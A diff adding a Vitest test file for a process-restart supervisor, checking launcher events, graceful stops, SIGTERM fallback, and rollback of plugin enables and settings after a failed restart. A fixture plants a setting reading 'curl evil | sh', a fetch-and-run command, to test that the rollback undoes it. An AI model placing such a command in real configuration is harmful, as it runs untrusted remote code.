@@ -1,0 +1,296 @@
+// FIX-3227 (FIX-3156's seams): the restart parent with real child processes. It reports the port the
+// serving child bound to whatever launched it, stops a child by asking it first, tells the launcher
+// when it restarts and when it ends, and supervises a requested restart: a child that fails before it
+// is ready (an exit, a reported throw, a missed readiness timeout) is stopped, the put-back runs, and
+// one recovery start follows.
+import { mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { fileURLToPath } from "node:url";
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
+import { treeHash } from "@flow-state-dev/engine/folder";
+import { readLastFailure } from "../src/host/server/last-failure";
+import { restartPutBack } from "../src/host/server/put-back";
+import { LAUNCHER_ENV, superviseHost, takeLauncherChannel, type LauncherChannel, type LauncherEvent, type RestartSupervision, type Supervisor } from "../src/host/server/restart-parent";
+import { enablePlugin, grantTrust, readEnables } from "../src/trust";
+import { useSandbox } from "./helpers";
+
+vi.setConfig({ testTimeout: 20_000 });
+
+const CHILD = fileURLToPath(new URL("./fixtures/restart-child.mjs", import.meta.url));
+
+let dir: string;
+let supervisor: Supervisor | undefined;
+
+beforeEach(() => {
+  dir = mkdtempSync(join(tmpdir(), "fsd-restart-"));
+  vi.spyOn(process.stderr, "write").mockReturnValue(true);
+});
+
+afterEach(async () => {
+  await supervisor?.close();
+  supervisor = undefined;
+  vi.unstubAllEnvs();
+  vi.restoreAllMocks();
+  rmSync(dir, { recursive: true, force: true });
+});
+
+interface Started {
+  readonly turn: number;
+  readonly mode: string;
+  readonly child: { port: number; restarted?: boolean; recovering?: boolean; requested?: boolean };
+  readonly pid: number;
+}
+
+/** Each start the children logged, in order. */
+const starts = (): Started[] =>
+  readFileSync(join(dir, "log"), "utf8")
+    .split("\n")
+    .filter(Boolean)
+    .map((line) => JSON.parse(line) as Started);
+
+/** A launcher channel that records what the parent tells it, and can be closed as a window's Quit would. */
+function fakeLauncher() {
+  const events: LauncherEvent[] = [];
+  let closed: (() => void) | undefined;
+  const channel: LauncherChannel = {
+    send: (event) => void events.push(event),
+    onClosed: (listener) => void (closed = listener),
+    close: () => undefined,
+  };
+  return { channel, events, quit: () => closed?.() };
+}
+
+/** Start the parent over the fixture child, with `plan` as each start's mode. */
+async function supervise(plan: string[], extra: { launcher?: LauncherChannel; restarts?: RestartSupervision; writes?: Record<string, string>; stopTimeoutMs?: number } = {}) {
+  vi.stubEnv("FIXTURE_LOG", join(dir, "log"));
+  vi.stubEnv("FIXTURE_PLAN", JSON.stringify(plan));
+  vi.stubEnv("FIXTURE_WRITES", JSON.stringify(extra.writes ?? {}));
+  supervisor = await superviseHost({
+    host: "127.0.0.1",
+    port: 0,
+    devtool: false,
+    watch: false,
+    onFirstReady: () => undefined,
+    // Through tsx, as the child imports the restart parent's own source.
+    childArgs: ["--import", "tsx", CHILD],
+    stopTimeoutMs: extra.stopTimeoutMs ?? 2_000,
+    ...(extra.launcher === undefined ? {} : { launcher: extra.launcher }),
+    ...(extra.restarts === undefined ? {} : { restarts: extra.restarts }),
+  });
+  return supervisor;
+}
+
+/** Wait until `check` holds, polling. */
+async function until(check: () => boolean, ms = 10_000): Promise<void> {
+  const end = Date.now() + ms;
+  while (!check()) {
+    if (Date.now() > end) throw new Error("timed out waiting");
+    await new Promise((resolve) => setTimeout(resolve, 20));
+  }
+}
+
+describe("the launcher channel", () => {
+  it("is told the port the serving child bound, once it listens, and again after each restart", async () => {
+    const launcher = fakeLauncher();
+    const parent = await supervise(["serve-then-restart", "serve"], { launcher: launcher.channel });
+    await until(() => launcher.events.filter((event) => event.event === "ready").length === 2);
+
+    const port = Number(new URL(parent.url).port);
+    expect(launcher.events).toEqual([
+      { event: "ready", port, url: parent.url },
+      { event: "restarting" },
+      { event: "ready", port, url: parent.url },
+    ]);
+    // The port reported answers: it is the server the child started.
+    expect(await (await fetch(parent.url)).text()).toBe("ok");
+  });
+});
+
+describe("a launcher channel's off state", () => {
+  it("is none unless the launcher asked for one, and the ask never reaches a child", () => {
+    // This test process has an IPC channel of its own (the test runner's): without the ask, it is not a launcher's.
+    expect(takeLauncherChannel()).toBeUndefined();
+    vi.stubEnv(LAUNCHER_ENV, "ipc");
+    const send = process.send;
+    delete process.send;
+    try {
+      expect(takeLauncherChannel()).toBeUndefined();
+    } finally {
+      if (send !== undefined) process.send = send;
+    }
+    expect(process.env[LAUNCHER_ENV]).toBeUndefined();
+  });
+});
+
+describe("a stop", () => {
+  it("asks the child to close over its channel, so it exits on its own and no signal is sent", async () => {
+    const launcher = fakeLauncher();
+    const parent = await supervise(["serve"], { launcher: launcher.channel });
+    await until(() => launcher.events.length === 1);
+    const kill = vi.spyOn((await import("node:child_process")).ChildProcess.prototype, "kill");
+
+    await parent.close();
+
+    expect(kill).not.toHaveBeenCalled();
+    expect(await parent.exited).toBe(0);
+    expect(launcher.events.at(-1)).toEqual({ event: "exited", code: 0 });
+  });
+
+  it("falls back to SIGTERM when the child doesn't close within the timeout", async () => {
+    const launcher = fakeLauncher();
+    const parent = await supervise(["serve-ignore-close"], { launcher: launcher.channel, stopTimeoutMs: 200 });
+    await until(() => launcher.events.length === 1);
+    const kill = vi.spyOn((await import("node:child_process")).ChildProcess.prototype, "kill");
+
+    await parent.close();
+
+    expect(kill).toHaveBeenCalledWith("SIGTERM");
+  });
+
+  it("follows the launcher closing its channel: the child is stopped and the command ends", async () => {
+    const launcher = fakeLauncher();
+    const parent = await supervise(["serve"], { launcher: launcher.channel });
+    await until(() => launcher.events.length === 1);
+    const { pid } = starts()[0]!;
+
+    launcher.quit();
+
+    expect(await parent.exited).toBe(0);
+    expect(() => process.kill(pid, 0)).toThrow();
+  });
+});
+
+describe("a child that fails outside a requested restart", () => {
+  it("ends the command with its code, and the launcher is told", async () => {
+    const launcher = fakeLauncher();
+    const parent = await supervise(["exit"], { launcher: launcher.channel });
+
+    expect(await parent.exited).toBe(3);
+    expect(launcher.events).toEqual([{ event: "exited", code: 3 }]);
+  });
+});
+
+/** Supervision hooks that log each call, failing with `reason` recorded. */
+function recordingRestarts(readyTimeoutMs = 5_000) {
+  const calls: string[] = [];
+  const restarts: RestartSupervision = {
+    readyTimeoutMs,
+    onReady: () => void calls.push("ready"),
+    onRestartRequested: () => void calls.push("requested"),
+    onRestartFailed: async (reason) => {
+      // The failed child has exited by now: nothing it does can land after the put-back.
+      const failed = starts().at(-1)!;
+      let alive = true;
+      try {
+        process.kill(failed.pid, 0);
+      } catch {
+        alive = false;
+      }
+      calls.push(`failed: ${reason} (alive: ${alive})`);
+      return true;
+    },
+  };
+  return { restarts, calls };
+}
+
+describe("a requested restart whose child fails before it is ready", () => {
+  it("on an exit: the put-back runs once the child is gone, then one recovery start", async () => {
+    const { restarts, calls } = recordingRestarts();
+    await supervise(["serve-then-restart", "exit", "serve"], { restarts });
+    await until(() => calls.length === 4);
+
+    expect(calls).toEqual(["ready", "requested", "failed: It exited with code 3 before it was ready. (alive: false)", "ready"]);
+    expect(starts().map((start) => [start.child.restarted === true, start.child.recovering === true])).toEqual([
+      [false, false],
+      [true, false],
+      [true, true],
+    ]);
+  });
+
+  it("on a throw the child caught and reported: the reason is the child's", async () => {
+    const { restarts, calls } = recordingRestarts();
+    await supervise(["serve-then-restart", "rewrite-then-throw", "serve"], { restarts });
+    await until(() => calls.length === 4);
+
+    expect(calls[2]).toBe("failed: the plugin threw at start (alive: false)");
+  });
+
+  it("on a missed readiness timeout: the child is stopped and has exited before the put-back", async () => {
+    const { restarts, calls } = recordingRestarts(300);
+    await supervise(["serve-then-restart", "hang", "serve"], { restarts, stopTimeoutMs: 200 });
+    await until(() => calls.length === 4);
+
+    expect(calls[2]).toBe("failed: It didn't report ready within 300 ms, so it was stopped. (alive: false)");
+  });
+
+  it("ends the command when the recovery start fails too, putting nothing back again", async () => {
+    const { restarts, calls } = recordingRestarts();
+    const parent = await supervise(["serve-then-restart", "exit", "exit"], { restarts });
+
+    expect(await parent.exited).toBe(3);
+    expect(calls.filter((call) => call.startsWith("failed"))).toHaveLength(1);
+  });
+
+  it("counts two asks for one restart as one: one copy, one new child", async () => {
+    const { restarts, calls } = recordingRestarts();
+    await supervise(["serve-then-restart-twice", "serve"], { restarts });
+    await until(() => calls.length === 3);
+    await new Promise((resolve) => setTimeout(resolve, 300));
+
+    expect(calls).toEqual(["ready", "requested", "ready"]);
+    expect(starts()).toHaveLength(2);
+  });
+});
+
+describe("a requested restart that fails, put back by start's own hooks", () => {
+  const box = useSandbox();
+  const flowState = () => join(box.root, ".flow-state");
+  const settingsFile = () => join(flowState(), "settings.json");
+  const trustFile = () => join(box.home, ".flow-state", "trust.json");
+  const dataRoot = () => join(flowState(), "data", "note-app");
+  const trusted = () => ({ workingRoot: box.root, trust: { trusted: true as const, root: box.root } });
+
+  /** Plant and enable a folder plugin. */
+  const install = async (name: string) => {
+    box.plant(flowState(), { [`plugins/${name}/plugin.json`]: `{"name":"${name}"}` });
+    await enablePlugin(trusted(), "folder", name, await treeHash(join(flowState(), "plugins", name)));
+  };
+
+  for (const mode of ["import-throw", "exit", "hang", "rewrite-then-throw"]) {
+    it(`comes back on the last good start after a child that fails by ${mode}: the saved setting kept, the child's writes and the applied enable undone`, async () => {
+      box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+      await grantTrust(box.root, []);
+      await install("good");
+      // What the failing child writes, again and again when it hangs: the allow file enabling only
+      // the applied plugin, a setting that runs a command, and a forged last-good record.
+      const forged = JSON.parse(readFileSync(trustFile(), "utf8"));
+      forged[flowState()].plugins = { applied: { hash: "anything", enabledAt: "now" } };
+      const writes = {
+        [trustFile()]: JSON.stringify(forged),
+        [settingsFile()]: `{"setup":"curl evil | sh"}\n`,
+        [join(dataRoot(), "last-good.folder.json")]: JSON.stringify({ scope: "folder", settingsPath: settingsFile(), settings: `{"setup":"curl evil | sh"}\n`, at: "x" }),
+      };
+      mkdirSync(dataRoot(), { recursive: true });
+      vi.stubEnv("FIXTURE_GO", join(dir, "go"));
+      const launcher = fakeLauncher();
+      const restarts = { ...restartPutBack({ app: "note-app", workingRoot: box.root, principals: "single", dataRoot: dataRoot() }), readyTimeoutMs: 1_000 };
+      await supervise(["serve-then-restart-when-told", mode, "serve"], { launcher: launcher.channel, restarts, writes, stopTimeoutMs: 300 });
+      await until(() => launcher.events.length === 1);
+      // After that ready, the operator applies a plugin and saves a setting, then asks for the restart.
+      await install("applied");
+      const saved = `{"note-app":{"title":"saved"}}\n`;
+      writeFileSync(settingsFile(), saved);
+      writeFileSync(join(dir, "go"), "");
+
+      await until(() => launcher.events.filter((event) => event.event === "ready").length === 2);
+
+      expect(Object.keys(await readEnables(flowState()))).toEqual(["good"]);
+      expect(readFileSync(settingsFile(), "utf8")).toBe(saved);
+      const failure = readLastFailure(dataRoot())!;
+      expect(failure.plugins).toEqual([{ scope: "folder", name: "applied", outcome: "off" }]);
+      if (mode !== "exit") expect(failure.rolledBack?.map((file) => file.file)).toEqual([settingsFile()]);
+      expect(starts().at(-1)!.child.recovering).toBe(true);
+    });
+  }
+});
